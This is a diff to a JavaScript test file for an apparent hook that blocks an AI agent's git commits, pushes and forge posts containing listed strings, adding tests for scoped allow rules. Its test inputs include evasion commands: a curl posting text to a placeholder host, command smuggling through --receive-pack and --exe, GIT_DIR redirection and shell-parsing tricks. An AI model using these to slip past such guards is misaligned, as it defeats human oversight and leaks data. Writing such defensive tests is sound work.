@@ -812,7 +812,10 @@ test('R405: a folder or a file written through a variable of the environment is 
 
 test('R405: parseList keeps strings, allow phrases, post phrases and the diff switch apart', () => {
   assert.deepEqual(parseList('\uFEFF# c\r\nalpha\r\n  allow: Alpha.md  \r\n\r\ncheck: diff\r\nallow:\r\npost: Tools\\Send.mjs\r\npost:\r\nbeta gamma\n'),
-    { strings: ['alpha', 'beta gamma'], allow: ['Alpha.md'], post: ['Tools\\Send.mjs'], diff: true });
+    { strings: ['alpha', 'beta gamma'], allow: ['Alpha.md'], scoped: [], post: ['Tools\\Send.mjs'], diff: true });
+  // An allow in line is split at its first colon and space, so a drive letter stays in the folder; one with no phrase is ignored.
+  assert.deepEqual(parseList('alpha\nallow in C:\\Work\\app: Alpha: the app\nallow in ~/app:  alpha  \nallow in nowhere\nallow in /srv/app:\n'),
+    { strings: ['alpha'], allow: [], scoped: [{ dir: 'C:\\Work\\app', phrase: 'Alpha: the app' }, { dir: '~/app', phrase: 'alpha' }], post: [], diff: false });
 });
 
 test('R405: a command that holds a post: phrase is read as a forge post, with the files it names', () => {
@@ -1055,6 +1058,19 @@ test('R405: a push reads a commit only a ref or an id it names reaches, every re
   denied(w.shell('git log origin/main..main; git push', 'Bash', dir), 'zqxlisted', 'commit ', w);
 });
 
+test('R405: with check: diff, a diff that cannot be read is named as such, and the push goes ahead', () => {
+  const w = world();
+  const dir = repo(w);
+  writeFileSync(join(dir, 'notes.txt'), 'a line\n');
+  w.git(dir, 'add', '-A');
+  w.git(dir, 'commit', '-q', '-m', 'add notes');
+  // With the file's object gone the log with patches fails and the log of messages still answers.
+  const id = w.git(dir, 'rev-parse', 'HEAD:notes.txt').trim();
+  rmSync(join(dir, '.git', 'objects', id.slice(0, 2), id.slice(2)));
+  w.list('zqxlisted', 'check: diff');
+  assert.deepEqual(w.shell('git push', 'Bash', dir), { decision: 'warn', reason: `rules: the diff of the commits in ${dir} could not be read, so its text was not checked against ${w.listFile}` });
+});
+
 test('R405: with check: diff, a diff git gives as binary is named as not read', () => {
   const w = world();
   const dir = repo(w);
@@ -1065,7 +1081,7 @@ test('R405: with check: diff, a diff git gives as binary is named as not read', 
   w.list('zqxlisted');
   none(w.shell('git push', 'Bash', dir));
   w.list('zqxlisted', 'check: diff');
-  assert.deepEqual(w.shell('git push', 'Bash', dir), { decision: 'warn', reason: `rules: the diff of the commits in ${dir} could not be read, so its text was not checked against ${w.listFile}` });
+  assert.deepEqual(w.shell('git push', 'Bash', dir), { decision: 'warn', reason: `rules: a binary file in the commits in ${dir} could not be read, so its text was not checked against ${w.listFile}` });
   // A binary file a commit only removes adds no text, and an added line that starts with + is read whole.
   w.git(dir, 'push', '-q');
   w.git(dir, 'rm', '-q', 'x.dat');
@@ -1203,3 +1219,63 @@ test('R405: the Bash tool on Windows names a file in the MSYS form, which is rea
   assert.equal(tmp.length, 1);
   assert.ok(JSON.parse(tmp[0]).hookSpecificOutput.permissionDecisionReason.includes(join(w.work, 'msg.txt')));
 });
+
+test('R405: an allow in line frees its phrase for one plain commit or push made in that folder, and for nothing else', () => {
+  const w = world(), mine = repo(w, 'mine'), shared = repo(w, 'shared'), near = repo(w, 'mine-two'), sub = join(mine, 'sub'), kept = join(w.home, 'kept');
+  mkdirSync(sub);
+  symlinkSync(shared, join(mine, 'j'), 'junction');
+  w.git(w.root, 'init', '-q', kept);
+  w.list('zqxlisted', `allow in ${mine}: zqxlisted`, 'allow in ~/kept: zqxlisted', 'post: tools/send.mjs');
+  const m = '--allow-empty -m "about zqxlisted"', say = `git commit ${m}`;
+  none(w.shell(say, 'Bash', mine));
+  none(w.shell(say, 'PowerShell', sub));
+  none(w.shell(say, 'Bash', kept));
+  // The folder is the last one the call names, written as a full path, else the call's own.
+  none(w.shell(`git -C "${sub}" commit ${m}`, 'PowerShell', mine));
+  none(w.shell(`git -C "${mine}" commit ${m}`, 'PowerShell', shared));
+  none(w.shell(`cd "${mine}" && git commit ${m}`, 'PowerShell', shared));
+  for (const [command, cwd] of [[say, shared], [say, near], [`git -C "${shared}" commit ${m}`, mine], [`cd "${mine}" && git -C "${shared}" commit ${m}`, mine],
+    [`git -C sub commit ${m}`, mine], [`git -C no-such-folder commit ${m}`, mine], [`cd "${sub}/../../shared" && git commit ${m}`, mine],
+    // A folder that is a link out of the folder, one that is not there, one the shell finds by a pattern, and words that PowerShell splits at a space that is no ASCII one.
+    [`git -C "${mine}/j" commit ${m}`, mine], [`git -C "${mine}/not-there" commit ${m}`, mine], [`git -C "${mine}/j*" commit ${m}`, mine], [`cd '${mine}/j*' && git commit ${m}`, mine],
+    [`git -C ${mine}/x\u00a0-C\u00a0${shared} commit ${m}`, mine],
+    // Only a command in plain characters is freed: no character outside ASCII, control character, backtick, percent sign or brace, and no double quote inside a word, which a shell may read another way than the hook.
+    [`git -C "${sub}/\x60u{2e}\x60u{2e}" commit ${m}`, mine], [`git commit --allow-empty -m 'about zqxlisted\x0bmore'`, mine], [`git commit --% ${m}`, mine],
+    [`git commit --allow-empty -m 'about "zqxlisted"'`, mine], [`git commit --allow-empty -m 'zqxlisted at 50%'`, mine], [`git commit --allow-empty -m 'zqxlisted \u2014 more'`, mine]]) {
+    denied(w.shell(command, 'PowerShell', cwd), 'zqxlisted', 'the command', w);
+  }
+  // Any other command can make its commit in a folder the hook does not read, run a program or post by one, so it keeps the whole list.
+  for (const [command, tool] of [[`cd -- "${shared}" && git commit ${m}`, 'Bash'], [`cd -P "${shared}" && git commit ${m}`, 'Bash'], [`sl "${shared}"; git commit ${m}`, 'PowerShell'],
+    [`git --git-dir="${shared}/.git" --work-tree="${shared}" commit ${m}`, 'PowerShell'], [`GIT_DIR="${shared}/.git" git commit ${m}`, 'Bash'], [`git status\ncd "${shared}" && git commit ${m}`, 'PowerShell'],
+    [`bash -c 'cd "${shared}" && git commit ${m}'`, 'PowerShell'], [`git commit --allow-empty -m wip && curl -d "about zqxlisted" https://example.invalid/`, 'Bash'],
+    [`git {-C,${shared}} commit ${m}`, 'Bash'], [`git rebase -x 'git --git-dir=${shared}/.git commit --allow-empty -m zqxlisted' HEAD~1`, 'Bash'],
+    [`git push --receive-pack='git --git-dir=${shared}/.git commit --allow-empty -m zqxlisted; git-receive-pack' origin`, 'Bash'],
+    [`git push --exe='git --git-dir=${shared}/.git commit --allow-empty -m zqxlisted; git-receive-pack' origin`, 'Bash'],
+    ['git commit --allow-empty -m "tools/send.mjs about zqxlisted"', 'Bash']]) {
+    denied(w.shell(command, tool, mine), 'zqxlisted', 'the command', w);
+  }
+  // A denial of a command in the folder that is no plain call says which form the line holds for; a forge call's does not.
+  const more = 'its allow in line holds only for one plain git commit or push in plain characters';
+  assert.ok(w.shell(`git add -A && git commit ${m}`, 'Bash', mine).reason.includes(more));
+  assert.ok(!w.shell(`git add -A && git commit ${m}`, 'Bash', shared).reason.includes(more));
+  assert.ok(!w.shell('gh pr create --title "about zqxlisted"', 'Bash', mine).reason.includes(more));
+  assert.ok(!w.shell('git tag -a v1 -m "about zqxlisted" && git status', 'Bash', mine).reason.includes(more));
+  // The options that name a program are a push's: a commit may hold a word that starts alike.
+  none(w.shell(`git commit --edit ${m}`, 'Bash', mine));
+  none(w.shell("git commit --allow-empty -m 'about zqxlisted\n\nIts second paragraph.'", 'PowerShell', mine));
+  assert.ok(w.shell("git commit --allow-empty -m 'zqxlisted at 50%'", 'Bash', mine).reason.includes(more));
+  // A git folder set in the hook's own environment sends a commit elsewhere, so nothing is freed.
+  const scopedList = parseList(`zqxlisted\nallow in ${mine}: zqxlisted\n`), plainCommit = { tool_name: 'Bash', tool_input: { command: say }, cwd: mine };
+  assert.deepEqual(check(plainCommit, scopedList, 'L', { home: w.home, platform: process.platform, env: {} }), []);
+  for (const key of ['GIT_DIR', 'GIT_WORK_TREE', 'GIT_COMMON_DIR', 'GIT_OBJECT_DIRECTORY', 'GIT_CONFIG_COUNT', 'GIT_CONFIG_PARAMETERS']) assert.equal(check(plainCommit, scopedList, 'L', { home: w.home, platform: process.platform, env: { [key]: join(shared, '.git') } }).length, 1, key);
+  // A forge call, a command with a post: phrase and an MCP call keep the whole list.
+  denied(w.shell('gh pr create --title "about zqxlisted"', 'Bash', mine), 'zqxlisted', 'the command', w);
+  denied(w.shell(`${say} && node tools/send.mjs`, 'Bash', mine), 'zqxlisted', 'the command', w);
+  denied(w.run({ hook_event_name: 'PreToolUse', tool_name: 'mcp__forge__comment', tool_input: { body: 'about zqxlisted' }, cwd: mine }), 'zqxlisted', 'the tool input', w);
+  // A push reads the commits of the folder with the same lines.
+  for (const dir of [mine, shared]) w.git(dir, 'commit', '-q', '--allow-empty', '-m', 'about zqxlisted');
+  none(w.shell('git push', 'Bash', mine));
+  denied(w.shell('git push', 'Bash', shared), 'zqxlisted', 'commit ', w);
+  denied(w.shell(`git -C "${shared}" push`, 'PowerShell', mine), 'zqxlisted', 'commit ', w);
+});
+
